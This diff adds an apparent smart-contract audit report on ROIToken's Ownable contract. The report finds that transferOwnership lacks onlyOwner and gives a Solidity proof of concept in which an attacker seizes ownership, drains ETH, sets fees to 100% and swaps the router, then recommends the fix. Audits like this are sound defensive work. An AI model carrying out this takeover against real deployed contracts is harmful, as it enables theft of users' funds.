@@ -1,0 +1,98 @@
+# Access Control Audit Report
+
+## Critical Finding: Missing `onlyOwner` Modifier on `transferOwnership`
+
+### Vulnerable Function
+
+**Function `transferOwnership`** in the `Ownable` contract (both files, approximately line 125-129 in MainContractFlattened.sol and line 125-129 in ROIToken.sol):
+
+```solidity
+function transferOwnership(address newOwner) public virtual {
+    require(newOwner != address(0), "Ownable: new owner is the zero address");
+    emit OwnershipTransferred(_owner, newOwner);
+    _owner = newOwner;
+}
+```
+
+### Reason
+
+The `transferOwnership` function is **missing the `onlyOwner` modifier**, unlike the standard OpenZeppelin `Ownable` implementation. This means **any external address can call this function and take ownership of the contract** without authorization. Compare this to `renounceOwnership()` which correctly uses `onlyOwner`.
+
+Once an attacker becomes the owner, they gain full control over all owner-restricted functionality, including:
+
+| Function | Impact |
+|---|---|
+| `Sweep()` / `Sweep(uint256)` | Drain all ETH from the contract |
+| `transferForeignToken()` | Drain all other ERC20 tokens |
+| `setMarketingAddress()` | Redirect marketing fees |
+| `setTaxFeePercent()` / `setSellFee()` / `setBuyFee()` | Set fees to 100% (rug pull) |
+| `excludeFromFee()` | Grant fee exemptions |
+| `setMaxTxAmount()` | Manipulate transaction limits |
+| `changeRouterVersion()` | Redirect trading to malicious router |
+| `setSwapAndLiquifyEnabled()` | Disable liquidity mechanisms |
+
+### Proof of Concept
+
+```solidity
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.4;
+
+// ... (include all contract dependencies from ROIToken.sol)
+
+contract AccessControlPoC {
+    ROIToken token;
+    address attacker = address(0xEvil);
+    address originalOwner;
+    
+    function setUp() public {
+        token = new ROIToken();
+        originalOwner = token.owner();
+        // Verify original owner is set
+        assert(token.owner() == originalOwner);
+    }
+    
+    function testAnyoneCanTakeOwnership() public {
+        setUp();
+        
+        // Step 1: Attacker (non-owner) calls transferOwnership
+        // No onlyOwner modifier, so this succeeds
+        vm.prank(attacker);
+        token.transferOwnership(attacker);
+        
+        // Step 2: Verify attacker is now the owner
+        assert(token.owner() == attacker);
+        
+        // Step 3: Attacker can now drain contract ETH
+        vm.prank(attacker);
+        token.Sweep(); // Drains all ETH to attacker (now owner)
+        
+        // Step 4: Attacker can set fees to 100%
+        vm.prank(attacker);
+        token.setTaxFeePercent(100);
+        vm.prank(attacker);
+        token.setLiquidityFeePercent(100);
+        
+        // Step 5: Attacker can change marketing address to themselves
+        vm.prank(attacker);
+        token.setMarketingAddress(payable(attacker));
+        
+        // Step 6: Attacker can change router to a malicious one
+        vm.prank(attacker);
+        token.changeRouterVersion(address(0xMaliciousRouter));
+    }
+}
+```
+
+### Recommendation
+
+Add the `onlyOwner` modifier to the `transferOwnership` function:
+
+```solidity
+function transferOwnership(address newOwner) public virtual onlyOwner {
+    require(newOwner != address(0), "Ownable: new owner is the zero address");
+    emit OwnershipTransferred(_owner, newOwner);
+    _owner = newOwner;
+}
+```
+
+This matches the standard OpenZeppelin implementation and ensures only the current owner can delegate ownership to a new address.
